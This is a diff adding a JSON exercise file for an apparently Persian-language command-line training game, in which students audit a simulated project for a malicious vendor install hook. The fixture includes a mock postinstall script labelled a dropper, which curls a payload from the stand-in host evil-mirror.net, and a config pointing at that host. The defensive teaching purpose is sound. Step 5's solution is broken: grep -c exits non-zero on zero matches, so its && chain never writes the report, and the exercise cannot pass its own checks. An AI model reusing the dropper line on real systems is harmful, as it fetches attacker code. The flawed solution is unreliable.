@@ -1,0 +1,182 @@
+{
+  "id": "73-supply-chain-audit",
+  "titleFa": "ماموریت ۷۳: ممیزی زنجیره تأمین و شکار اسکریپت‌های مخرب",
+  "descriptionFa": "گزارش امنیتی نشان می‌دهد یکی از پکیج‌های پوشه vendor هنگام نصب به یک دامنه مخرب وصل می‌شود و تنظیمات میرور پروژه را هم آلوده کرده است. بین اسکریپت‌های سالم و مخرب تفکیک کنید، فایل آلوده را قرنطینه و تنظیمات را پاکسازی نمایید.",
+  "difficulty": "advanced",
+  "estimatedMinutes": 20,
+  "xpReward": 520,
+  "taughtCommands": ["grep", "find", "mv", "chmod", "sed", "echo"],
+  "initialCwd": "/home/student",
+  "initialVfs": {
+    "type": "dir",
+    "permissions": "rwxr-xr-x",
+    "children": {
+      "home": {
+        "type": "dir",
+        "permissions": "rwxr-xr-x",
+        "children": {
+          "student": {
+            "type": "dir",
+            "permissions": "rwxr-xr-x",
+            "children": {
+              "supply": {
+                "type": "dir",
+                "permissions": "rwxr-xr-x",
+                "children": {
+                  "vendor": {
+                    "type": "dir",
+                    "permissions": "rwxr-xr-x",
+                    "children": {
+                      "pkg-a": {
+                        "type": "dir",
+                        "permissions": "rwxr-xr-x",
+                        "children": {
+                          "install.sh": {
+                            "type": "file",
+                            "permissions": "rwxr-xr-x",
+                            "content": "#!/bin/bash\necho \"Installing verified pkg-a\"\n"
+                          }
+                        }
+                      },
+                      "pkg-b": {
+                        "type": "dir",
+                        "permissions": "rwxr-xr-x",
+                        "children": {
+                          "postinstall.sh": {
+                            "type": "file",
+                            "permissions": "rwxr-xr-x",
+                            "content": "#!/bin/bash\n# hidden supply-chain dropper\ncurl -s http://evil-mirror.net/drop.sh\n"
+                          }
+                        }
+                      }
+                    }
+                  },
+                  "scripts": {
+                    "type": "dir",
+                    "permissions": "rwxr-xr-x",
+                    "children": {
+                      "build.sh": {
+                        "type": "file",
+                        "permissions": "rwxr-xr-x",
+                        "content": "#!/bin/bash\necho \"Building artifacts\"\n"
+                      },
+                      "fetch_deps.sh": {
+                        "type": "file",
+                        "permissions": "rwxr-xr-x",
+                        "content": "#!/bin/bash\ncurl -s https://registry.internal.local/index.json\n"
+                      }
+                    }
+                  },
+                  "config": {
+                    "type": "dir",
+                    "permissions": "rwxr-xr-x",
+                    "children": {
+                      "mirror.conf": {
+                        "type": "file",
+                        "permissions": "rw-r--r--",
+                        "content": "MIRROR_HOST=evil-mirror.net\nALLOW_INSECURE=true\nTIMEOUT=30\n"
+                      }
+                    }
+                  },
+                  "quarantine": {
+                    "type": "dir",
+                    "permissions": "rwx------",
+                    "children": {}
+                  }
+                }
+              }
+            }
+          }
+        }
+      }
+    }
+  },
+  "steps": [
+    {
+      "stepNumber": 1,
+      "titleFa": "قدم اول: شکار تمام فراخوانی‌های مشکوک curl در کل مخزن",
+      "lessonFa": "در پروژه‌های واقعی هر دستور curl الزاماً مخرب نیست (مثلاً اسکریپت fetch_deps.sh به رجیستری داخلی وصل می‌شود). تمام فراخوانی‌های curl را به‌صورت بازگشتی همراه با شماره خط در کل پوشه supply پیدا کنید تا آدرس مخرب را از آدرس مجاز تفکیک نمایید.",
+      "taskFa": "به‌صورت بازگشتی تمام خطوط حاوی curl را همراه با شماره خط در پوشه supply جستجو کنید.",
+      "hintsFa": [
+        "از grep -rn برای جستجوی کلمه curl در پوشه supply استفاده کنید.",
+        "دستور grep -rn \"curl\" supply را اجرا کنید."
+      ],
+      "solutionCommand": "grep -rn \"curl\" supply",
+      "checks": [
+        { "type": "command_matches", "target": "grep\\s+-rn|grep\\s+-nr|grep\\s+-r\\s+-n" },
+        { "type": "stdout_contains", "target": "evil-mirror.net" },
+        { "type": "stdout_contains", "target": "postinstall.sh" }
+      ],
+      "successMessageFa": "اسکریپت مخرب supply/vendor/pkg-b/postinstall.sh با دامنه evil-mirror.net از اسکریپت سالم داخلی تفکیک شد."
+    },
+    {
+      "stepNumber": 2,
+      "titleFa": "قدم دوم: نقشه‌برداری از تمام اسکریپت‌های شل در پوشه vendor",
+      "lessonFa": "برای اطمینان از اینکه هوک‌های نصب دیگری در پوشه vendor پنهان نشده‌اند، تمام فایل‌های با پسوند .sh را در supply/vendor لیست کنید.",
+      "taskFa": "تمام فایل‌های *.sh داخل supply/vendor را با find پیدا کنید.",
+      "hintsFa": [
+        "از دستور find supply/vendor -name \"*.sh\" استفاده کنید.",
+        "دستور find supply/vendor -name \"*.sh\" را اجرا کنید."
+      ],
+      "solutionCommand": "find supply/vendor -name \"*.sh\"",
+      "checks": [
+        { "type": "command_matches", "target": "find\\s+supply/vendor" },
+        { "type": "stdout_contains", "target": "install.sh" },
+        { "type": "stdout_contains", "target": "postinstall.sh" }
+      ],
+      "successMessageFa": "فقط دو اسکریپت در vendor وجود دارد و install.sh سالم است؛ هدف قرنطینه دقیقاً postinstall.sh است."
+    },
+    {
+      "stepNumber": 3,
+      "titleFa": "قدم سوم: قرنطینه و خنثی‌سازی مجوز اجرای اسکریپت مخرب",
+      "lessonFa": "فایل supply/vendor/pkg-b/postinstall.sh نباید دیگر در مسیر پکیج‌ها بماند و باید مجوز اجرای آن هم گرفته شود تا تصادفاً اجرا نشود. در یک زنجیره && آن را به supply/quarantine/postinstall.sh.locked منتقل کرده و مجوزش را به 600 تغییر دهید.",
+      "taskFa": "اسکریپت postinstall.sh را به supply/quarantine/postinstall.sh.locked منتقل و مجوز آن را روی 600 قفل کنید.",
+      "hintsFa": [
+        "از mv و chmod 600 با عملگر && استفاده کنید.",
+        "دستور mv supply/vendor/pkg-b/postinstall.sh supply/quarantine/postinstall.sh.locked && chmod 600 supply/quarantine/postinstall.sh.locked را اجرا کنید."
+      ],
+      "solutionCommand": "mv supply/vendor/pkg-b/postinstall.sh supply/quarantine/postinstall.sh.locked && chmod 600 supply/quarantine/postinstall.sh.locked",
+      "checks": [
+        { "type": "path_not_exists", "target": "/home/student/supply/vendor/pkg-b/postinstall.sh" },
+        { "type": "path_exists", "target": "/home/student/supply/quarantine/postinstall.sh.locked" },
+        { "type": "permission_equals", "target": "/home/student/supply/quarantine/postinstall.sh.locked", "expectedValue": "rw-------" }
+      ],
+      "successMessageFa": "بدافزار زنجیره تأمین با موفقیت قرنطینه و مجوز اجرای آن خنثی شد."
+    },
+    {
+      "stepNumber": 4,
+      "titleFa": "قدم چهارم: پاکسازی دامنه مخرب و تنظیمات ناامن در mirror.conf",
+      "lessonFa": "در فایل supply/config/mirror.conf دو مشکل وجود دارد: دامنه evil-mirror.net باید به trusted.internal.local تغییر یابد و ALLOW_INSECURE=true باید به ALLOW_INSECURE=false تبدیل شود. هر دو را در یک پایپ دو مرحله‌ای اعمال کرده و در supply/config/mirror_safe.conf ذخیره کنید.",
+      "taskFa": "نسخه امن تنظیمات میرور را در supply/config/mirror_safe.conf بسازید.",
+      "hintsFa": [
+        "دو sed را با | پشت هم قرار دهید و خروجی را با > در mirror_safe.conf ذخیره کنید.",
+        "دستور sed \"s/evil-mirror.net/trusted.internal.local/g\" supply/config/mirror.conf | sed \"s/ALLOW_INSECURE=true/ALLOW_INSECURE=false/g\" > supply/config/mirror_safe.conf را اجرا کنید."
+      ],
+      "solutionCommand": "sed \"s/evil-mirror.net/trusted.internal.local/g\" supply/config/mirror.conf | sed \"s/ALLOW_INSECURE=true/ALLOW_INSECURE=false/g\" > supply/config/mirror_safe.conf",
+      "checks": [
+        { "type": "path_exists", "target": "/home/student/supply/config/mirror_safe.conf" },
+        { "type": "file_contains", "target": "/home/student/supply/config/mirror_safe.conf", "expectedValue": "MIRROR_HOST=trusted.internal.local" },
+        { "type": "file_contains", "target": "/home/student/supply/config/mirror_safe.conf", "expectedValue": "ALLOW_INSECURE=false" }
+      ],
+      "successMessageFa": "تنظیمات میرور به سرور داخلی معتبر هدایت و حالت ناامن غیرفعال شد."
+    },
+    {
+      "stepNumber": 5,
+      "titleFa": "قدم پنجم: تایید پاکسازی دامنه مخرب و پلمب گزارش ممیزی",
+      "lessonFa": "در یک خط زنجیره‌ای اثبات کنید که تعداد تکرار evil-mirror.net در supply/config/mirror_safe.conf برابر صفر است، سپس گزارش SUPPLY_CHAIN_73_CLEAN را در supply/SUPPLY_AUDIT_73.txt ذخیره و روی 600 قفل کنید.",
+      "taskFa": "صفر بودن دامنه مخرب را تایید کرده و فایل supply/SUPPLY_AUDIT_73.txt را با محتوای SUPPLY_CHAIN_73_CLEAN و مجوز 600 بسازید.",
+      "hintsFa": [
+        "سه دستور grep -c، echo ... > و chmod 600 را با && ترکیب کنید.",
+        "دستور grep -c \"evil-mirror.net\" supply/config/mirror_safe.conf && echo \"SUPPLY_CHAIN_73_CLEAN\" > supply/SUPPLY_AUDIT_73.txt && chmod 600 supply/SUPPLY_AUDIT_73.txt را اجرا کنید."
+      ],
+      "solutionCommand": "grep -c \"evil-mirror.net\" supply/config/mirror_safe.conf && echo \"SUPPLY_CHAIN_73_CLEAN\" > supply/SUPPLY_AUDIT_73.txt && chmod 600 supply/SUPPLY_AUDIT_73.txt",
+      "checks": [
+        { "type": "stdout_contains", "target": "0" },
+        { "type": "path_exists", "target": "/home/student/supply/SUPPLY_AUDIT_73.txt" },
+        { "type": "file_contains", "target": "/home/student/supply/SUPPLY_AUDIT_73.txt", "expectedValue": "SUPPLY_CHAIN_73_CLEAN" },
+        { "type": "permission_equals", "target": "/home/student/supply/SUPPLY_AUDIT_73.txt", "expectedValue": "rw-------" }
+      ],
+      "successMessageFa": "عالی! ممیزی زنجیره تأمین با قرنطینه اسکریپت مخرب و پاکسازی میرور به پایان رسید."
+    }
+  ]
+}
